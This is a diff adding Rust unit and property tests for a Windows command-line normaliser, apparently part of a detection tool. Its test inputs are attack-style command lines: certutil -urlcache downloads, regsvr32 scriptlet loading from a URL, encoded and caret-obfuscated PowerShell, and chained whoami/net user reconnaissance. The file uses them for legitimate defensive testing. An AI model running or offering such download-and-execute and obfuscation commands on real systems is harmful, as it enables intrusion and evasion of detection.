@@ -1,0 +1,196 @@
+//! Command-line normaliser tests (#175).
+
+use proptest::prelude::*;
+
+use super::*;
+
+fn parse(line: &str) -> LaunchCommandLine {
+    LaunchCommandLine::parse(line, None)
+}
+
+#[test]
+fn switch_prefixes_are_canonical_for_known_binaries() {
+    for line in [
+        "certutil -urlcache -f http://x/a out.exe",
+        "certutil /urlcache /f http://x/a out.exe",
+        "CERTUTIL.EXE \u{2013}urlcache \u{2014}f http://x/a out.exe",
+        r#""C:\Windows\System32\certutil.exe" --urlcache -f http://x/a out.exe"#,
+    ] {
+        let l = parse(line);
+        assert_eq!(l.image(), "certutil", "{line}");
+        assert_eq!(
+            l.canonical_folded(),
+            "certutil -urlcache -f http://x/a out.exe",
+            "{line}"
+        );
+        assert_eq!(l.switches()[0].name, "urlcache");
+    }
+}
+
+#[test]
+fn switch_values_keep_their_case_and_separator() {
+    let l = parse("regsvr32 /s /n /u /i:HTTP://x/a.sct scrobj.dll");
+    let sw: Vec<String> = l.switches().iter().map(Switch::token).collect();
+    assert_eq!(sw, ["-s", "-n", "-u", "-i:HTTP://x/a.sct"]);
+    assert_eq!(
+        l.canonical(),
+        "regsvr32 -s -n -u -i:HTTP://x/a.sct scrobj.dll"
+    );
+}
+
+#[test]
+fn unknown_binaries_keep_their_slashes() {
+    let l = parse("tool.exe /urlcache -x");
+    assert!(l.switches().is_empty());
+    assert_eq!(l.canonical(), "tool /urlcache -x");
+}
+
+#[test]
+fn paths_are_not_switches() {
+    let l = parse(r"msiexec /i C:\x\a.msi /qn");
+    assert_eq!(l.canonical(), r"msiexec -i C:\x\a.msi -qn");
+    let l = parse("certutil -decode /tmp/a /tmp/b");
+    assert_eq!(l.tokens(), ["-decode", "/tmp/a", "/tmp/b"]);
+}
+
+#[test]
+fn powershell_parameters_get_their_full_name() {
+    for line in [
+        "powershell -e SQBFAFgA",
+        "powershell -enc SQBFAFgA",
+        "powershell /EncodedCommand SQBFAFgA",
+        "pwsh.exe -ec SQBFAFgA",
+        "powershell \u{2013}eNc SQBFAFgA",
+    ] {
+        let l = parse(line);
+        assert_eq!(l.switches()[0].name, "encodedcommand", "{line}");
+        assert!(
+            l.canonical_folded().contains("-encodedcommand sqbfafga"),
+            "{line}"
+        );
+    }
+}
+
+#[test]
+fn cmd_carets_and_empty_quotes_are_removed() {
+    let l = LaunchCommandLine::parse("c^m^d /c p^o^w^e^r^s^h^e^l^l -c whoami", Some("cmd.exe"));
+    assert_eq!(l.image(), "cmd");
+    assert_eq!(l.segments().len(), 1);
+    assert_eq!(l.segments()[0].image(), "powershell");
+    let l = parse(r#"cmd.exe /c pow""ershell -nop -c x"#);
+    assert_eq!(l.segments()[0].image(), "powershell");
+}
+
+#[test]
+fn cmd_segments_split_on_operators_outside_quotes() {
+    let l = parse(
+        r#"cmd /c "whoami & net user && certutil -urlcache -f http://x a | findstr "a&b" ^& x""#,
+    );
+    let images: Vec<&str> = l.segments().iter().map(LaunchCommandLine::image).collect();
+    assert_eq!(images, ["whoami", "net", "certutil", "findstr"]);
+    assert_eq!(l.segments()[3].tokens(), ["a&b", "&", "x"]);
+    assert!(
+        l.segments()[2]
+            .canonical_folded()
+            .starts_with("certutil -urlcache")
+    );
+}
+
+#[test]
+fn cmd_without_run_switch_has_no_segments() {
+    assert!(parse("cmd.exe").segments().is_empty());
+    assert!(parse("cmd.exe /q").segments().is_empty());
+    // `/c` must not be found inside the program name.
+    assert!(parse(r#""C:\a /c\cmd.exe""#).segments().is_empty());
+}
+
+#[test]
+fn cmd_nesting_is_bounded() {
+    let mut line = "whoami".to_owned();
+    for _ in 0..(MAX_NESTING + 3) {
+        line = format!("cmd /c {line}");
+    }
+    let l = parse(&line);
+    assert!(l.launches().len() <= MAX_NESTING + 1);
+}
+
+#[test]
+fn segments_are_bounded() {
+    let line = format!("cmd /c {}", "a&".repeat(100));
+    assert_eq!(parse(&line).segments().len(), MAX_SEGMENTS);
+}
+
+#[test]
+fn image_hint_wins_over_argv0() {
+    let l = LaunchCommandLine::parse(
+        "notepad.exe -urlcache",
+        Some(r"C:\Windows\System32\certutil.exe"),
+    );
+    assert_eq!(l.image(), "certutil");
+    assert_eq!(l.image_name(), "certutil.exe");
+    assert_eq!(l.switches()[0].name, "urlcache");
+}
+
+#[test]
+fn long_lines_are_truncated() {
+    let line = format!("certutil {}", "a".repeat(MAX_COMMAND_LINE_CHARS));
+    let l = parse(&line);
+    assert!(l.truncated());
+    assert_eq!(l.raw(), line);
+}
+
+#[test]
+fn empty_input() {
+    let l = parse("");
+    assert_eq!(l.image(), "");
+    assert!(l.tokens().is_empty());
+    assert!(l.segments().is_empty());
+}
+
+#[test]
+fn encoded_command_is_decoded_by_the_shared_parser() {
+    // "whoami" in UTF-16LE.
+    let l = parse("powershell -enc dwBoAG8AYQBtAGkA");
+    assert_eq!(l.base().decoded_text.as_deref(), Some("whoami"));
+}
+
+proptest! {
+    #![proptest_config(ProptestConfig::with_cases(512))]
+
+    /// Never panics on arbitrary input; the work and output are bounded.
+    #[test]
+    fn never_panics_and_stays_bounded(line in "\\PC{0,256}") {
+        let l = parse(&line);
+        prop_assert!(l.tokens().len() <= line.len() + 1);
+        prop_assert!(l.launches().len() <= 1 + MAX_SEGMENTS * (MAX_NESTING + 1) * MAX_SEGMENTS);
+    }
+
+    /// cmd-flavoured input: carets, quotes, operators.
+    #[test]
+    fn cmd_like_input(body in "[a-z ^\"&|/\\-]{0,128}") {
+        let l = parse(&format!("cmd /c {body}"));
+        prop_assert!(l.segments().len() <= MAX_SEGMENTS);
+        for seg in l.launches() {
+            prop_assert_eq!(seg.canonical_folded(), seg.canonical().to_lowercase());
+        }
+    }
+
+    /// `/x` and `-x` give the same canonical form for known binaries.
+    #[test]
+    fn slash_and_dash_agree(names in proptest::collection::vec("[a-z]{1,10}", 0..6)) {
+        let dash: Vec<String> = names.iter().map(|n| format!("-{n}")).collect();
+        let slash: Vec<String> = names.iter().map(|n| format!("/{n}")).collect();
+        let a = parse(&format!("certutil {}", dash.join(" ")));
+        let b = parse(&format!("certutil {}", slash.join(" ")));
+        prop_assert_eq!(a.canonical(), b.canonical());
+    }
+
+    /// Normalisation is idempotent on the canonical text.
+    #[test]
+    fn canonical_is_a_fixed_point(names in proptest::collection::vec("[a-z]{1,8}", 0..6)) {
+        let line = format!("certutil /{}", names.join(" /"));
+        let once = parse(&line);
+        let twice = parse(once.canonical());
+        prop_assert_eq!(once.canonical(), twice.canonical());
+    }
+}
